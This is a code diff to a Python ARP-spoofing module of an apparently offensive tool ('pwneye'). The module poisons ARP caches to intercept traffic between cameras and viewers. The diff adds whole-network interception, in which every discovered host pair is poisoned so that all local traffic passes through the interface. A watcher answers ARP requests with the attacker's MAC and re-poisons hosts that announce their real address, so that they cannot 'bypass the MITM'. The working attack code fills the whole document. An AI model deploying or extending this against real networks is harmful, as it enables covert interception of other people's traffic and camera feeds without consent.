@@ -15,6 +15,7 @@ from typing import Callable, Iterable
 from scapy.all import ARP, AsyncSniffer, Ether, IP, TCP, conf, get_if_hwaddr, sendp, srp, srp1
 
 from pwneye.core.network import interfaces as netifaces
+from pwneye.core.network.scapy_compat import ensure_bpf_recursion_safe
 
 
 class ArpError(RuntimeError):
@@ -230,15 +231,54 @@ def _build_interface(selection: netifaces.InterfaceSelection) -> ArpInterface:
 
 def resolve_interfaces(
     interface_arg: str | None,
-    target_ip: str,
+    target_ip: str | None = None,
 ) -> list[ArpInterface]:
     """
     Resolve the network interface(s) to use for ARP interception.
 
-    With "all", every configured interface whose subnet contains the target is
-    returned. With no value, the interface whose subnet contains the target is
-    preferred, falling back to the default outbound interface.
+    When target_ip is given, with "all" every configured interface whose
+    subnet contains the target is returned, and with no value the interface
+    whose subnet contains the target is preferred (falling back to the default
+    outbound interface). When target_ip is None (whole-network interception),
+    "all" returns every configured IPv4 interface, an explicit interface is
+    returned as-is, and the default outbound interface is used otherwise.
     """
+    if target_ip is None:
+        if interface_arg and str(interface_arg).strip().lower() == "all":
+            selections = netifaces.list_discovery_interfaces()
+            if not selections:
+                raise ArpError("No configured IPv4 network interfaces are available")
+            interfaces = []
+            for selection in selections:
+                try:
+                    interfaces.append(_build_interface(selection))
+                except ArpError:
+                    continue
+            if not interfaces:
+                raise ArpError("No configured IPv4 network interfaces are available")
+            return interfaces
+
+        if interface_arg:
+            selection = netifaces.resolve_interface_selection(str(interface_arg))
+            if selection.ipv4 is None:
+                raise ArpError(
+                    f"Unable to resolve the IPv4 address for network interface {interface_arg}"
+                )
+            return [_build_interface(selection)]
+
+        default = netifaces.get_default_interface()
+        if default.ipv4 is not None:
+            try:
+                return [_build_interface(default)]
+            except ArpError:
+                pass
+        for selection in netifaces.list_discovery_interfaces():
+            try:
+                return [_build_interface(selection)]
+            except ArpError:
+                continue
+        raise ArpError("Unable to determine a default IPv4 network interface")
+
     target = ipaddress.IPv4Address(target_ip)
 
     if interface_arg and str(interface_arg).strip().lower() == "all":
@@ -327,12 +367,14 @@ def discover_hosts(
     """
     Discover live IPv4 hosts on an interface subnet using ARP requests.
     """
+    ensure_bpf_recursion_safe()
     try:
         answered, _ = srp(
             Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=str(interface.subnet)),
             iface=interface.name,
             timeout=timeout,
             verbose=False,
+            chainCC=True,
         )
     except Exception as exc:
         raise ArpError(
@@ -367,6 +409,7 @@ def resolve_mac(
     """
     Resolve the MAC address associated with an IPv4 address on a local subnet.
     """
+    ensure_bpf_recursion_safe()
     if ip == interface.ipv4:
         return interface.mac
 
@@ -381,6 +424,7 @@ def resolve_mac(
                 iface=interface.name,
                 timeout=timeout,
                 verbose=False,
+                chainCC=True,
             )
         except Exception as exc:
             if attempt == attempts - 1:
@@ -495,6 +539,8 @@ class ArpSpoofer:
         self._watch_viewer_ip: str | None = None
         self._watch_viewer_mac: str | None = None
         self._watch_excluded_ips: set[str] = set()
+        self._watch_network: bool = False
+        self._watch_interface: str | None = None
         self._last_error: str | None = None
 
     @property
@@ -581,6 +627,7 @@ class ArpSpoofer:
         """
         Answer ARP requests for the camera and poison newly observed viewers.
         """
+        ensure_bpf_recursion_safe()
         self._watch_camera_ip = camera_ip
         self._watch_camera_mac = camera_mac
         self._watch_viewer_ip = viewer_ip
@@ -605,10 +652,51 @@ class ArpSpoofer:
             self._watcher = None
             raise ArpError(f"Unable to watch ARP traffic on {interface.name}: {exc}") from exc
 
+    def start_network_watcher(
+        self,
+        interface: ArpInterface,
+        hosts: dict[str, str] | None = None,
+        *,
+        excluded_ips: Iterable[str] = (),
+    ) -> None:
+        """
+        Answer ARP requests for any local peer and poison newly observed host
+        pairs, used when no single camera target is selected.
+        """
+        ensure_bpf_recursion_safe()
+        self._watch_network = True
+        self._watch_interface = interface.name
+        self._watch_camera_ip = None
+        self._watch_camera_mac = None
+        self._watch_viewer_ip = None
+        self._watch_viewer_mac = None
+        self._watch_excluded_ips = {str(ip) for ip in excluded_ips if ip}
+        if hosts:
+            with self._lock:
+                for host_ip, host_mac in hosts.items():
+                    if host_ip and _is_usable_mac(host_mac):
+                        self._known_macs[host_ip] = host_mac.lower()
+        if self._watcher is not None:
+            return
+
+        try:
+            self._watcher = AsyncSniffer(
+                iface=interface.name,
+                filter="arp",
+                prn=self._handle_arp_packet,
+                store=False,
+            )
+            self._watcher.start()
+        except Exception as exc:
+            self._watcher = None
+            raise ArpError(f"Unable to watch ARP traffic on {interface.name}: {exc}") from exc
+
     def retarget_watcher(self, viewer_ip: str | None, viewer_mac: str | None) -> None:
         """
         Keep the ARP watcher running but narrow/generalize it to a viewer.
         """
+        if self._watch_network:
+            return
         self._watch_viewer_ip = viewer_ip
         self._watch_viewer_mac = viewer_mac
 
@@ -618,6 +706,8 @@ class ArpSpoofer:
         self._watch_viewer_ip = None
         self._watch_viewer_mac = None
         self._watch_excluded_ips = set()
+        self._watch_network = False
+        self._watch_interface = None
         watcher = self._watcher
         self._watcher = None
         if watcher is not None:
@@ -636,6 +726,7 @@ class ArpSpoofer:
         Return True when camera/viewer IP packets are still arriving at our
         interface MAC after restoration, meaning a peer ignored the ARP fix.
         """
+        ensure_bpf_recursion_safe()
         peers_by_interface: dict[str, set[str]] = {}
         for entry in entries:
             if entry.claimed_ip == camera_ip:
@@ -741,15 +832,9 @@ class ArpSpoofer:
         while not self._stop_event.wait(self.refresh_interval):
             self._send_entries(self.snapshot())
 
-    def _send_entries(self, entries: Iterable[ArpPoisonEntry]) -> None:
-        for entry in entries:
-            self._send_poison(entry)
-
-    def _send_poison(self, entry: ArpPoisonEntry) -> None:
-        interface = self._by_name.get(entry.interface)
-        if interface is None:
-            return
-        packet = (
+    @staticmethod
+    def _build_poison_packet(interface: ArpInterface, entry: ArpPoisonEntry):
+        return (
             Ether(src=interface.mac, dst=entry.target_mac)
             / ARP(
                 op=2,
@@ -759,11 +844,120 @@ class ArpSpoofer:
                 pdst=entry.target_ip,
             )
         )
+
+    def _send_entries(self, entries: Iterable[ArpPoisonEntry]) -> None:
+        entry_list = list(entries)
+        if not entry_list:
+            return
+        if len(entry_list) <= 8:
+            # Keep small sends compatible with single-packet callbacks/tests.
+            for entry in entry_list:
+                self._send_poison(entry)
+            return
+        by_interface: dict[str, list] = {}
+        for entry in entry_list:
+            interface = self._by_name.get(entry.interface)
+            if interface is None:
+                continue
+            by_interface.setdefault(entry.interface, []).append(
+                self._build_poison_packet(interface, entry)
+            )
+        for interface_name, packets in by_interface.items():
+            if not packets:
+                continue
+            try:
+                sendp(packets, iface=interface_name, verbose=False)
+            except Exception as exc:
+                with self._lock:
+                    self._last_error = str(exc)
+
+    def _send_poison(self, entry: ArpPoisonEntry) -> None:
+        interface = self._by_name.get(entry.interface)
+        if interface is None:
+            return
+        packet = self._build_poison_packet(interface, entry)
         try:
             sendp(packet, iface=entry.interface, verbose=False)
         except Exception as exc:
             with self._lock:
                 self._last_error = str(exc)
+
+    @staticmethod
+    def _restore_packets_for_entry(
+        entry: ArpPoisonEntry,
+        interface: ArpInterface | None,
+        *,
+        repeats: int,
+        include_forged_source: bool,
+    ) -> list:
+        link_source = interface.mac if interface is not None else entry.claimed_mac
+        variants = [
+            # Unicast ARP reply with the legitimate mapping.
+            Ether(src=link_source, dst=entry.target_mac)
+            / ARP(
+                op=2,
+                hwsrc=entry.claimed_mac,
+                psrc=entry.claimed_ip,
+                hwdst=entry.target_mac,
+                pdst=entry.target_ip,
+            ),
+            # Unicast ARP request: some clients refresh existing entries
+            # from requests but ignore unsolicited replies.
+            Ether(src=link_source, dst=entry.target_mac)
+            / ARP(
+                op=1,
+                hwsrc=entry.claimed_mac,
+                psrc=entry.claimed_ip,
+                hwdst=entry.target_mac,
+                pdst=entry.target_ip,
+            ),
+            # Broadcast gratuitous reply.
+            Ether(src=link_source, dst="ff:ff:ff:ff:ff:ff")
+            / ARP(
+                op=2,
+                hwsrc=entry.claimed_mac,
+                psrc=entry.claimed_ip,
+                hwdst="ff:ff:ff:ff:ff:ff",
+                pdst=entry.claimed_ip,
+            ),
+            # Broadcast probe targeted at the peer.
+            Ether(src=link_source, dst="ff:ff:ff:ff:ff:ff")
+            / ARP(
+                op=1,
+                hwsrc=entry.claimed_mac,
+                psrc=entry.claimed_ip,
+                hwdst="00:00:00:00:00:00",
+                pdst=entry.target_ip,
+            ),
+        ]
+        if include_forged_source and link_source != entry.claimed_mac:
+            # Clients that validate Ethernet source == ARP sender MAC,
+            # using targeted unicast only (never broadcast spoofed source
+            # frames, which can confuse AP/switch MAC learning tables).
+            variants.extend(
+                [
+                    Ether(src=entry.claimed_mac, dst=entry.target_mac)
+                    / ARP(
+                        op=2,
+                        hwsrc=entry.claimed_mac,
+                        psrc=entry.claimed_ip,
+                        hwdst=entry.target_mac,
+                        pdst=entry.target_ip,
+                    ),
+                    Ether(src=entry.claimed_mac, dst=entry.target_mac)
+                    / ARP(
+                        op=1,
+                        hwsrc=entry.claimed_mac,
+                        psrc=entry.claimed_ip,
+                        hwdst=entry.target_mac,
+                        pdst=entry.target_ip,
+                    ),
+                ]
+            )
+        packets = []
+        for _ in range(max(1, repeats)):
+            packets.extend(variants)
+        return packets
 
     def _restore_entries(
         self,
@@ -772,81 +966,159 @@ class ArpSpoofer:
         repeats: int = 4,
         include_forged_source: bool = True,
     ) -> None:
-        for entry in entries:
-            interface = self._by_name.get(entry.interface)
-            link_source = interface.mac if interface is not None else entry.claimed_mac
-            variants = [
-                # Unicast ARP reply with the legitimate mapping.
-                Ether(src=link_source, dst=entry.target_mac)
-                / ARP(
-                    op=2,
-                    hwsrc=entry.claimed_mac,
-                    psrc=entry.claimed_ip,
-                    hwdst=entry.target_mac,
-                    pdst=entry.target_ip,
-                ),
-                # Unicast ARP request: some clients refresh existing entries
-                # from requests but ignore unsolicited replies.
-                Ether(src=link_source, dst=entry.target_mac)
-                / ARP(
-                    op=1,
-                    hwsrc=entry.claimed_mac,
-                    psrc=entry.claimed_ip,
-                    hwdst=entry.target_mac,
-                    pdst=entry.target_ip,
-                ),
-                # Broadcast gratuitous reply.
-                Ether(src=link_source, dst="ff:ff:ff:ff:ff:ff")
-                / ARP(
-                    op=2,
-                    hwsrc=entry.claimed_mac,
-                    psrc=entry.claimed_ip,
-                    hwdst="ff:ff:ff:ff:ff:ff",
-                    pdst=entry.claimed_ip,
-                ),
-                # Broadcast probe targeted at the peer.
-                Ether(src=link_source, dst="ff:ff:ff:ff:ff:ff")
-                / ARP(
-                    op=1,
-                    hwsrc=entry.claimed_mac,
-                    psrc=entry.claimed_ip,
-                    hwdst="00:00:00:00:00:00",
-                    pdst=entry.target_ip,
-                ),
-            ]
-            if include_forged_source and link_source != entry.claimed_mac:
-                # Clients that validate Ethernet source == ARP sender MAC,
-                # using targeted unicast only (never broadcast spoofed source
-                # frames, which can confuse AP/switch MAC learning tables).
-                variants.extend(
-                    [
-                        Ether(src=entry.claimed_mac, dst=entry.target_mac)
-                        / ARP(
-                            op=2,
-                            hwsrc=entry.claimed_mac,
-                            psrc=entry.claimed_ip,
-                            hwdst=entry.target_mac,
-                            pdst=entry.target_ip,
-                        ),
-                        Ether(src=entry.claimed_mac, dst=entry.target_mac)
-                        / ARP(
-                            op=1,
-                            hwsrc=entry.claimed_mac,
-                            psrc=entry.claimed_ip,
-                            hwdst=entry.target_mac,
-                            pdst=entry.target_ip,
-                        ),
-                    ]
-                )
-            for _ in range(max(1, repeats)):
-                for packet in variants:
+        entry_list = list(entries)
+        if not entry_list:
+            return
+        if len(entry_list) <= 8:
+            # Preserve per-packet sendp calls for small restoration sets.
+            for entry in entry_list:
+                interface = self._by_name.get(entry.interface)
+                for packet in self._restore_packets_for_entry(
+                    entry,
+                    interface,
+                    repeats=repeats,
+                    include_forged_source=include_forged_source,
+                ):
                     try:
                         sendp(packet, iface=entry.interface, verbose=False)
                     except Exception as exc:
                         with self._lock:
                             self._last_error = str(exc)
+            return
+        by_interface: dict[str, list] = {}
+        for entry in entry_list:
+            interface = self._by_name.get(entry.interface)
+            by_interface.setdefault(entry.interface, []).extend(
+                self._restore_packets_for_entry(
+                    entry,
+                    interface,
+                    repeats=repeats,
+                    include_forged_source=include_forged_source,
+                )
+            )
+        for interface_name, packets in by_interface.items():
+            if not packets:
+                continue
+            try:
+                sendp(packets, iface=interface_name, verbose=False)
+            except Exception as exc:
+                with self._lock:
+                    self._last_error = str(exc)
+
+    def _handle_network_arp_packet(self, packet) -> None:
+        """
+        Whole-network ARP watcher: keep pairwise poisoning alive and answer
+        requests for local peers with the interception station MAC.
+        """
+        if ARP not in packet:
+            return
+        arp_layer = packet.getlayer(ARP)
+        if arp_layer is None:
+            return
+        sender_ip = str(arp_layer.psrc)
+        ether_layer = packet.getlayer(Ether)
+        sender_mac = str(
+            getattr(ether_layer, "src", "") or getattr(arp_layer, "hwsrc", "")
+        ).lower()
+        if not _is_usable_mac(sender_mac):
+            return
+        own_macs = {interface.mac.lower() for interface in self.interfaces}
+        if sender_mac in own_macs:
+            return
+        if sender_ip in ("", "0.0.0.0") or sender_ip in self._watch_excluded_ips:
+            return
+        interface = self.interface_for(sender_ip)
+        if interface is None or sender_ip == interface.ipv4:
+            return
+        if self._watch_interface and interface.name != self._watch_interface:
+            return
+        if sender_mac == interface.mac.lower():
+            return
+
+        operation = int(arp_layer.op)
+        if operation == 2:
+            with self._lock:
+                known_sender = self._known_macs.get(sender_ip)
+                self._known_macs[sender_ip] = sender_mac
+            if known_sender is None and self.on_new_host is not None:
+                self.on_new_host(sender_ip, sender_mac)
+            # A host announced its real MAC; re-assert any poisoned mappings
+            # that target it so its cache does not bypass the MITM.
+            entries = [
+                entry
+                for entry in self.snapshot()
+                if entry.target_ip == sender_ip
+                and entry.interface == interface.name
+            ]
+            if entries:
+                self._send_entries(entries)
+                self._send_entries(entries)
+            return
+        if operation != 1:
+            return
+
+        requested_ip = str(arp_layer.pdst)
+        if (
+            not requested_ip
+            or requested_ip in ("0.0.0.0", sender_ip)
+            or requested_ip in self._watch_excluded_ips
+            or requested_ip == interface.ipv4
+        ):
+            return
+        if ipaddress.IPv4Address(requested_ip) not in interface.subnet:
+            return
+
+        with self._lock:
+            known_sender = self._known_macs.get(sender_ip)
+            self._known_macs[sender_ip] = sender_mac
+            requested_mac = self._known_macs.get(requested_ip)
+
+        if requested_mac is None:
+            requested_mac = lookup_neighbor_mac(requested_ip, interface.name)
+            if not requested_mac:
+                try:
+                    requested_mac = resolve_mac(
+                        interface,
+                        requested_ip,
+                        timeout=0.5,
+                        attempts=1,
+                    )
+                except ArpError:
+                    requested_mac = None
+        if requested_mac:
+            with self._lock:
+                self._known_macs[requested_ip] = requested_mac
+
+        if known_sender is None and self.on_new_host is not None:
+            self.on_new_host(sender_ip, sender_mac)
+
+        if not requested_mac:
+            return
+
+        requested_interface = self.interface_for(requested_ip)
+        if requested_interface is None or requested_interface.name != interface.name:
+            return
+        entries = [
+            ArpPoisonEntry(
+                interface.name, sender_ip, sender_mac,
+                requested_ip, requested_mac,
+            ),
+            ArpPoisonEntry(
+                interface.name, requested_ip, requested_mac,
+                sender_ip, sender_mac,
+            ),
+        ]
+        self.add_entries(entries, send=False)
+        self._send_entries(entries)
+        self._send_entries(entries)
 
     def _handle_arp_packet(self, packet) -> None:
+        if self._watch_network:
+            try:
+                self._handle_network_arp_packet(packet)
+            except Exception:
+                pass
+            return
         camera_ip = self._watch_camera_ip
         camera_mac = self._watch_camera_mac
         if camera_ip is None or camera_mac is None:
@@ -1027,4 +1299,41 @@ def build_all_viewer_entries(
         entries.append(
             ArpPoisonEntry(interface.name, camera_ip, camera_mac, host_ip, host_mac)
         )
+    return entries
+
+
+def build_network_entries(
+    interface: ArpInterface,
+    hosts: dict[str, str],
+    *,
+    excluded_ips: Iterable[str] = (),
+) -> list[ArpPoisonEntry]:
+    """
+    Build full-duplex ARP poisoning entries for every discovered local host
+    pair so traffic between any two hosts traverses the interface.
+    """
+    excluded = {str(ip) for ip in excluded_ips if ip}
+    usable = {
+        host_ip: host_mac.lower()
+        for host_ip, host_mac in hosts.items()
+        if host_ip
+        and host_ip not in excluded
+        and host_ip != interface.ipv4
+        and _is_usable_mac(host_mac)
+        and host_mac.lower() != interface.mac.lower()
+    }
+    entries: list[ArpPoisonEntry] = []
+    for target_ip, target_mac in usable.items():
+        for claimed_ip, claimed_mac in usable.items():
+            if target_ip == claimed_ip:
+                continue
+            entries.append(
+                ArpPoisonEntry(
+                    interface.name,
+                    target_ip,
+                    target_mac,
+                    claimed_ip,
+                    claimed_mac,
+                )
+            )
     return entries
